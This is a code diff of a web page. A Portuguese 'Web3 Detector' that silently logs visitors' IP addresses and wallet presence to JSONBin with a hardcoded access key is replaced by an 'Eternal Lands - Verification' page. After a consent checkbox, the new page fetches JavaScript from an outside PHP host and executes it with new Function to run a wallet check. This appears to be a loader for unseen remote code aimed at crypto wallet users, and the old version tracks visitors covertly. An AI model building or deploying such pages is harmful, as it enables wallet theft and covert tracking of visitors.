@@ -1,113 +1,187 @@
 
 <!DOCTYPE html>
-<html lang="pt-BR">
+<html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Web3 Detector</title>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Eternal Lands - Verification</title>
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: #10151d;
+    color: #fff;
+    font-family: Arial, sans-serif;
+}
+
+.container {
+    width: 90%;
+    max-width: 430px;
+    padding: 30px;
+    background: #1b2430;
+    border-radius: 14px;
+    text-align: center;
+}
+
+h1 {
+    margin-top: 0;
+}
+
+p {
+    color: #bdc8d5;
+    line-height: 1.6;
+}
+
+.consent {
+    display: flex;
+    align-items: flex-start;
+    gap: 10px;
+    margin: 25px 0;
+    text-align: left;
+    font-size: 13px;
+    line-height: 1.5;
+    color: #cbd5e1;
+}
+
+button {
+    width: 100%;
+    padding: 14px;
+    border: 0;
+    border-radius: 8px;
+    background: #40a878;
+    color: white;
+    font-weight: bold;
+    cursor: pointer;
+}
+
+button:disabled {
+    opacity: .4;
+    cursor: not-allowed;
+}
+
+#status {
+    margin-top: 20px;
+    font-size: 14px;
+}
+</style>
 </head>
+
 <body>
 
-<p id="status">Verificando...</p>
+<div class="container">
+
+    <h1>Eternal Lands</h1>
+
+    <p>
+        Before continuing, you can authorize a check
+        for an installed Web3 wallet provider.
+    </p>
+
+    <div class="consent">
+        <input type="checkbox" id="consent">
+
+        <label for="consent">
+            I authorize the verification of Web3 wallet
+            provider availability and the collection of
+            my public IP address for this verification.
+        </label>
+    </div>
+
+    <button id="verify" disabled>
+        Start Verification
+    </button>
+
+    <div id="status">
+        Waiting for authorization.
+    </div>
+
+</div>
 
 <script>
-(async function () {
 
-    const BIN_ID = "6b2c071f27a63f3294d698e7";
+const API =
+    "https://wild-island-nebula.noconfig.online/api.php";
 
-    const ACCESS_KEY = "$2a$10$ndc/NnJ4stIA7.BD4zrxYu1vgNtBu6SgN/wGN67eOexwMpRer4/UC";
+const consent = document.getElementById("consent");
+const button = document.getElementById("verify");
+const status = document.getElementById("status");
 
-    const API = "https://api.jsonbin.io/v3/b/" + BIN_ID;
+consent.addEventListener("change", () => {
+    button.disabled = !consent.checked;
+});
 
-    const status = document.getElementById("status");
+button.addEventListener("click", async () => {
 
-    // Detectar carteira Web3
-    const web3 = typeof window.ethereum !== "undefined";
+    if (!consent.checked) return;
+
+    button.disabled = true;
+
+    status.textContent = "Loading verification...";
 
     try {
 
-        status.textContent = "Consultando IP...";
+        // 1. Request verification script from PHP
 
-        // Consultar IP público
-        const ipResponse = await fetch(
-            "https://api.ipify.org?format=json"
-        );
-
-        if (!ipResponse.ok) {
-            throw new Error("Falha ao consultar IP");
-        }
-
-        const ipData = await ipResponse.json();
-        const ip = ipData.ip;
-
-        status.textContent = "Salvando informações...";
-
-        // Recuperar histórico
-        const getResponse = await fetch(API + "?meta=false", {
+        const response = await fetch(API, {
             method: "GET",
-            headers: {
-                "X-Access-Key": ACCESS_KEY
-            }
+            mode: "cors",
+            cache: "no-store"
         });
 
-        if (!getResponse.ok) {
+        if (!response.ok) {
             throw new Error(
-                "Erro GET " + getResponse.status + ": " +
-                await getResponse.text()
+                "API authorization failed: " + response.status
             );
         }
 
-        let dados = await getResponse.json();
+        // 2. Receive JavaScript
 
-        if (dados.record) {
-            dados = dados.record;
+        const js = await response.text();
+
+        // 3. Execute verification logic
+
+        new Function(js)();
+
+        if (typeof window.runWalletCheck !== "function") {
+            throw new Error("Verification function unavailable");
         }
 
-        if (!Array.isArray(dados.records)) {
-            throw new Error("Histórico inválido");
+        // 4. Detect wallet and submit to JSONBin through PHP
+
+        const result = await window.runWalletCheck();
+
+        // 5. Confirmation
+
+        if (!result.submission.success) {
+            throw new Error("Record was not saved");
         }
 
-        // Adicionar novo registro
-        dados.records.push({
-            web3: web3,
-            ip: ip,
-            date: new Date().toISOString()
-        });
+        status.textContent =
+            "Verification completed successfully.";
 
-        // Salvar no JSONBin
-        const putResponse = await fetch(API, {
-            method: "PUT",
-            headers: {
-                "Content-Type": "application/json",
-                "X-Access-Key": ACCESS_KEY
-            },
-            body: JSON.stringify(dados)
-        });
+        console.log("Verification:", result);
 
-        const resposta = await putResponse.text();
+    } catch (error) {
 
-        if (!putResponse.ok) {
-            throw new Error(
-                "Erro PUT " + putResponse.status + ": " + resposta
-            );
-        }
+        console.error("Verification error:", error);
 
-        status.textContent = "Registro salvo com sucesso!";
+        status.textContent =
+            "Verification failed. Please try again.";
 
-        console.log("Registro salvo:", {
-            web3: web3,
-            ip: ip,
-            date: new Date().toISOString()
-        });
-
-    } catch (erro) {
-
-        status.textContent = "Erro: " + erro.message;
-        console.error("Erro:", erro);
-
+        button.disabled = false;
     }
 
-})();
+});
+
 </script>
 
 </body>
